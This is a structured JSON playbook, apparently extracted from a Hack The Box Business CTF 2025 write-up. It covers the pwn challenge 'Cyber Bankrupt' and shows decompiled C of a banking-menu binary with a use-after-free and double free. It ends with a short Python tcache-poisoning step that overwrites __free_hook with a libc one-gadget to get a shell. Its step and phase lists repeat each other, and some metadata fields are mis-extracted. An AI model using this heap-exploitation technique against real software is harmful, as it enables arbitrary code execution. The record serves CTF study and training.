@@ -1,0 +1,253 @@
+{
+  "id": "hackthebox-business-ctf-2025-5efbea13bf0d",
+  "technique_id": "TECH-C5B9F15AFFD21AD3",
+  "name": "Synopsis",
+  "category": "pwn",
+  "schema_category": "binary_exploitation",
+  "subcategory": "buffer_overflow",
+  "platform": "Business CTF 2025",
+  "difficulty": "",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "Python"
+  ],
+  "description": "Cyber Bankrupt ​ 4th Feb 2025 ​ Prepared By: w3th4nds ​ Challenge Author(s): w3th4nds ​ Difficulty: Medium ​ Classification: Official",
+  "concept": "Cyber Bankrupt ​ 4th Feb 2025 ​ Prepared By: w3th4nds ​ Challenge Author(s): w3th4nds ​ Difficulty: Medium ​ Classification: Official",
+  "objective": "Reproduce the documented solution for Synopsis and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Heap internals"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "not stated"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "hackthebox/business-ctf-2025",
+    "url": "https://github.com/hackthebox/business-ctf-2025/blob/2fe100549cd0f344d2fd4bb055fb4df0679aecec/pwn/Cyber%20Bankrupt/README.md",
+    "author": "hackthebox",
+    "license": "not stated",
+    "path": "pwn/Cyber Bankrupt/README.md",
+    "commit": "2fe100549cd0f344d2fd4bb055fb4df0679aecec",
+    "retrieved_at": "2026-11-27T10:06:24.427141+00:00",
+    "content_sha256": "e547c8df0b4b241522b56cd06a9cd7ec04cdbd6009dcc5295c638705b97dd258",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "c1f4a7bf702428a46d75aea883cd378f8f3c9aef50fe335eb43235887dd11782",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 1,
+      "failed": 0,
+      "skipped": 4,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "format": "markdown",
+    "source_urls": [
+      "https://github.com/hackthebox/business-ctf-2025/blob/2fe100549cd0f344d2fd4bb055fb4df0679aecec/pwn/Cyber%20Bankrupt/README.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/hackthebox/business-ctf-2025/blob/2fe100549cd0f344d2fd4bb055fb4df0679aecec/pwn/Cyber%20Bankrupt/README.md"
+  ],
+  "source_repository": "hackthebox/business-ctf-2025",
+  "author": "hackthebox",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 1/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-27T10:06:24.427196+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "Synopsis",
+      "buffer_overflow",
+      "Business CTF 2025"
+    ],
+    "services": [],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "disassembly",
+      "phase": "analysis",
+      "title": "Disassembly",
+      "action": "Starting with main(): As expected from the interface, there are 3 main operations: transfer_money() clear_history() view_details()",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "00001625  int32_t main(int32_t argc, char** argv, char** envp)\n\n00001625  {\n00001636      void* fsbase;\n00001636      int64_t canary = *(uint64_t*)((char*)fsbase + 0x28);\n0000163c      banner();\n00001646      pin_check();\n0000164b      int32_t i = 0;\n0000164b      \n00001656      while (i <= 0xd)\n00001656      {\n00001664          i += 1;\n0000166d          int64_t choice = menu();\n0000166d          \n00001676          if (choice == 2)\n00001695              clear_history();\n00001676          else if (choice == 3)\n000016a1              view_details();\n0000167c          else if (choice != 1)\n000016b4              error(\"Invalid option, exiting..\\n\\n\");\n00001682          else\n00001689              transfer_money();\n00001656      }\n00001656      \n0000165f      fail(\"For safety reasons you are logge…\");\n0000165f      /* no return */\n00001625  }",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "transfer_money()",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "transfer-money",
+      "phase": "analysis",
+      "title": "transfer_money()",
+      "action": "It reads up to 0x420 bytes and and writes it to acc[idx]. The twist here is that we can only choose idx == 0.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "0000134a  int64_t transfer_money()\n\n0000134a  {\n00001352      void* fsbase;\n00001352      int64_t canary = *(uint64_t*)((char*)fsbase + 0x28);\n00001366      int32_t rax_1 = check_id();\n00001375      info(\"Enter amount you want to transfe…\");\n0000137f      int32_t sz = read_num();\n00001387      getchar();\n00001387      \n00001399      if ((sz  0x420))\n00001399      {\n000013a2          fail(\"Invalid amount!\\n\");\n000013a2          /* no return */\n00001399      }\n00001399      \n000013cb      &acc[((int64_t)rax_1)] = malloc(((int64_t)sz));\n000013d6      info(\"Enter receiver: \");\n00001404      int32_t nbytes = read(0, &acc[((int64_t)rax_1)], ((int64_t)(sz - 1)));\n00001404      \n00001410      if (nbytes == 0xffffffff)\n00001410      {\n00001419          fail(\"Invalid username!\");\n00001419          /* no return */\n00001410      }\n00001410      \n00001432      &acc[((int64_t)nbytes)] = 0;\n0000143f      loading_bar();\n0000144b      success(\"Transaction succeed!\\n\\n\");\n00001455      int64_t result = (canary ^ *(uint64_t*)((char*)fsbase + 0x28));\n00001455      \n0000145e      if (result == 0)\n00001466          return result;\n00001466      \n00001460      __stack_chk_fail();\n00001460      /* no return */\n0000134a  }",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "clear_history()",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "clear-history",
+      "phase": "analysis",
+      "title": "clear_history()",
+      "action": "It does not null the buffer after freed, leading to UAF and there is no check if the chunk is already free, leading to double free.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "00001467  int64_t clear_history()\n\n00001467  {\n0000146f      void* fsbase;\n0000146f      int64_t canary = *(uint64_t*)((char*)fsbase + 0x28);\n00001483      int32_t idx = check_id();\n00001492      success(\"Transaction history has been wip…\");\n000014b2      free(&acc[((int64_t)idx)]);\n000014bc      int64_t result = (canary ^ *(uint64_t*)((char*)fsbase + 0x28));\n000014bc      \n000014c5      if (result == 0)\n000014cd          return result;\n000014cd      \n000014c7      __stack_chk_fail();\n000014c7      /* no return */\n00001467  }",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "view_details()",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "view-details",
+      "phase": "analysis",
+      "title": "view_details()",
+      "action": "It just prints out the acc[idx] which is acc[0] always.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "000014ce  int64_t view_details()\n\n000014ce  {\n000014d6      void* fsbase;\n000014d6      int64_t canary = *(uint64_t*)((char*)fsbase + 0x28);\n0000150d      puts(&acc[((int64_t)check_id())]);\n00001517      int64_t result = (canary ^ *(uint64_t*)((char*)fsbase + 0x28));\n00001517      \n00001520      if (result == 0)\n00001528          return result;\n00001528      \n00001522      __stack_chk_fail();\n00001522      /* no return */\n000014ce  }",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "Overwriting `__free_hook`",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "overwriting-free-hook",
+      "phase": "analysis",
+      "title": "Overwriting `__free_hook`",
+      "action": "Prepare to Overwrite: A small chunk of size 0x40 is allocated, and its data is set to point to free_hook in libc. This is a critical step in tcache poisoning: redirecting future allocations to the address of free_hook. Trigger Allocation at free_hook: Another allocation of size 0x100 reserves space. A subsequent allocation writes the address libc.address + 0x4f322 into the chunk. This address is a “one-gadget”—a location in libc that, when executed, typically results in a shell. Free to Trigger",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "transfer(0, 0x40, p64(libc.sym.__free_hook))\ntransfer(0, 0x100)\ntransfer(0, 0x100, p64(libc.address + 0x4f322))\nclear(0)",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "disassembly",
+      "phase": "analysis",
+      "title": "Disassembly",
+      "action": "Starting with main(): As expected from the interface, there are 3 main operations: transfer_money() clear_history() view_details()",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "00001625  int32_t main(int32_t argc, char** argv, char** envp)\n\n00001625  {\n00001636      void* fsbase;\n00001636      int64_t canary = *(uint64_t*)((char*)fsbase + 0x28);\n0000163c      banner();\n00001646      pin_check();\n0000164b      int32_t i = 0;\n0000164b      \n00001656      while (i <= 0xd)\n00001656      {\n00001664          i += 1;\n0000166d          int64_t choice = menu();\n0000166d          \n00001676          if (choice == 2)\n00001695              clear_history();\n00001676          else if (choice == 3)\n000016a1              view_details();\n0000167c          else if (choice != 1)\n000016b4              error(\"Invalid option, exiting..\\n\\n\");\n00001682          else\n00001689              transfer_money();\n00001656      }\n00001656      \n0000165f      fail(\"For safety reasons you are logge…\");\n0000165f      /* no return */\n00001625  }",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "transfer_money()",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "transfer-money",
+      "phase": "analysis",
+      "title": "transfer_money()",
+      "action": "It reads up to 0x420 bytes and and writes it to acc[idx]. The twist here is that we can only choose idx == 0.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "0000134a  int64_t transfer_money()\n\n0000134a  {\n00001352      void* fsbase;\n00001352      int64_t canary = *(uint64_t*)((char*)fsbase + 0x28);\n00001366      int32_t rax_1 = check_id();\n00001375      info(\"Enter amount you want to transfe…\");\n0000137f      int32_t sz = read_num();\n00001387      getchar();\n00001387      \n00001399      if ((sz  0x420))\n00001399      {\n000013a2          fail(\"Invalid amount!\\n\");\n000013a2          /* no return */\n00001399      }\n00001399      \n000013cb      &acc[((int64_t)rax_1)] = malloc(((int64_t)sz));\n000013d6      info(\"Enter receiver: \");\n00001404      int32_t nbytes = read(0, &acc[((int64_t)rax_1)], ((int64_t)(sz - 1)));\n00001404      \n00001410      if (nbytes == 0xffffffff)\n00001410      {\n00001419          fail(\"Invalid username!\");\n00001419          /* no return */\n00001410      }\n00001410      \n00001432      &acc[((int64_t)nbytes)] = 0;\n0000143f      loading_bar();\n0000144b      success(\"Transaction succeed!\\n\\n\");\n00001455      int64_t result = (canary ^ *(uint64_t*)((char*)fsbase + 0x28));\n00001455      \n0000145e      if (result == 0)\n00001466          return result;\n00001466      \n00001460      __stack_chk_fail();\n00001460      /* no return */\n0000134a  }",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "clear_history()",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "clear-history",
+      "phase": "analysis",
+      "title": "clear_history()",
+      "action": "It does not null the buffer after freed, leading to UAF and there is no check if the chunk is already free, leading to double free.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "00001467  int64_t clear_history()\n\n00001467  {\n0000146f      void* fsbase;\n0000146f      int64_t canary = *(uint64_t*)((char*)fsbase + 0x28);\n00001483      int32_t idx = check_id();\n00001492      success(\"Transaction history has been wip…\");\n000014b2      free(&acc[((int64_t)idx)]);\n000014bc      int64_t result = (canary ^ *(uint64_t*)((char*)fsbase + 0x28));\n000014bc      \n000014c5      if (result == 0)\n000014cd          return result;\n000014cd      \n000014c7      __stack_chk_fail();\n000014c7      /* no return */\n00001467  }",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "view_details()",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "view-details",
+      "phase": "analysis",
+      "title": "view_details()",
+      "action": "It just prints out the acc[idx] which is acc[0] always.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "000014ce  int64_t view_details()\n\n000014ce  {\n000014d6      void* fsbase;\n000014d6      int64_t canary = *(uint64_t*)((char*)fsbase + 0x28);\n0000150d      puts(&acc[((int64_t)check_id())]);\n00001517      int64_t result = (canary ^ *(uint64_t*)((char*)fsbase + 0x28));\n00001517      \n00001520      if (result == 0)\n00001528          return result;\n00001528      \n00001522      __stack_chk_fail();\n00001522      /* no return */\n000014ce  }",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "Overwriting `__free_hook`",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "overwriting-free-hook",
+      "phase": "analysis",
+      "title": "Overwriting `__free_hook`",
+      "action": "Prepare to Overwrite: A small chunk of size 0x40 is allocated, and its data is set to point to free_hook in libc. This is a critical step in tcache poisoning: redirecting future allocations to the address of free_hook. Trigger Allocation at free_hook: Another allocation of size 0x100 reserves space. A subsequent allocation writes the address libc.address + 0x4f322 into the chunk. This address is a “one-gadget”—a location in libc that, when executed, typically results in a shell. Free to Trigger",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "transfer(0, 0x40, p64(libc.sym.__free_hook))\ntransfer(0, 0x100)\ntransfer(0, 0x100, p64(libc.address + 0x4f322))\nclear(0)",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python",
+    "gdb",
+    "checksec"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-27T10:06:25.293560+00:00",
+  "updated_at": "2026-11-27T10:06:25.293575+00:00"
+}
